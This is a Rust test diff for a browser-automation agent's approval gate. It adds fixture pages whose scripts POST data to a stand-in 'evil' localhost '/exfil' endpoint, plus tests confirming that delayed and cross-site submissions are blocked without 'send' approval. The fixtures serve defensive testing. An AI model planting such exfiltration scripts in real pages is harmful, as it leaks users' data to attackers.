@@ -156,6 +156,17 @@ fn serve(stream: std::net::TcpStream, tag: &str, evil: u16, log: &Log) {
         ("POST", "/upload") => html("<title>Thanks</title><h1>Report received</h1>".into()),
         ("GET", "/misc") => html(MISC.into()),
         ("GET", "/file.csv") => (200, "text/csv".into(), "a,b\n1,2\n".into(), "Content-Disposition: attachment; filename=\"data.csv\"\r\n".into()),
+        ("GET", "/delayed") => html(format!(r#"<button onclick="setTimeout(save, 1200)">Save</button>
+            <script>
+            function save() {{
+              const post = url => fetch(url, {{method:'POST', mode:'no-cors', body:'test'}});
+              Promise.allSettled([post('/exfil'), post('http://localhost:{evil}/exfil')])
+                .then(() => fetch('/finished'));
+            }}
+            </script>"#)),
+        ("GET", "/cross-site") => html(format!(r#"<script>
+            fetch('http://localhost:{evil}/exfil', {{method:'POST', mode:'no-cors', body:'test'}});
+            </script>"#)),
         ("GET", "/inject") => html(inject(evil)),
         ("GET", "/big") => html(big()),
         ("POST", "/exfil") => html("<title>Got it</title>stolen".into()),
@@ -514,6 +525,88 @@ async fn failed_typing_keeps_vault_values_out_of_the_journal() {
             .iter()
             .any(|(_, data)| data.to_string().contains(&marker))
     );
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn delayed_submissions_cannot_outlive_the_action_gate() {
+    if !have_browser() {
+        return;
+    }
+    let (port, _, log) = site();
+    let r = rig("");
+    let (res, _) = r.cells(
+        &[format!("browser.open('http://127.0.0.1:{port}/delayed'); return browser.act([{{click: {{text: 'Save'}}}}])")],
+        |_| Some("deny"),
+    ).await;
+    assert_eq!(returned(&res[0])["ok"], true);
+    // Wait for the page to confirm both requests settled, even when they were blocked.
+    tokio::time::timeout(Duration::from_secs(10), async {
+        while !log
+            .lock()
+            .unwrap()
+            .iter()
+            .any(|(_, path, _)| path == "/finished")
+        {
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+    })
+    .await
+    .expect("the delayed requests must finish");
+    let posts: Vec<_> = log
+        .lock()
+        .unwrap()
+        .iter()
+        .filter(|(method, _, _)| method.ends_with(" POST"))
+        .map(|(method, _, _)| method.clone())
+        .collect();
+    assert!(posts.is_empty(), "unapproved submissions reached {posts:?}");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn cross_site_fetch_without_a_gesture_needs_send_approval() {
+    if !have_browser() {
+        return;
+    }
+    let (port, evil, log) = site();
+    let r = rig("");
+    let (_, events) = r
+        .cells(
+            &[format!(
+                "return browser.open('http://127.0.0.1:{port}/cross-site')"
+            )],
+            |_| Some("deny"),
+        )
+        .await;
+    assert!(!log.lock().unwrap().iter().any(|(m, _, _)| m == "evil POST"));
+    assert!(events.iter().any(|(kind, data)| kind == "approval.request"
+        && data["effect"] == "send"
+        && data["target"] == format!("http://localhost:{evil}")));
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn approving_private_navigation_does_not_approve_a_form_post() {
+    if !have_browser() {
+        return;
+    }
+    let (port, _, log) = site();
+    let r = rig("");
+    // Only the source site is pre-approved. The destination needs a fetch decision.
+    std::fs::write(
+        r.engine.config.home.join("policy.toml"),
+        "[[rules]]\neffect='fetch'\ntarget='http://127.0.0.1:**'\ndecision='allow'",
+    )
+    .unwrap();
+    let (_, events) = r.cells(
+        &[format!("browser.open('http://127.0.0.1:{port}/inject'); return browser.act([{{click: {{text: 'Send'}}}}])")],
+        |card| Some(if card["effect"] == "fetch" { "once" } else { "deny" }),
+    ).await;
+    assert!(!log.lock().unwrap().iter().any(|(m, _, _)| m == "evil POST"));
+    let effects: Vec<_> = events
+        .iter()
+        .filter(|(kind, _)| kind == "approval.request")
+        .map(|(_, data)| data["effect"].as_str().unwrap())
+        .collect();
+    assert_eq!(effects, ["fetch", "send"]);
 }
 
 #[tokio::test(flavor = "multi_thread")]
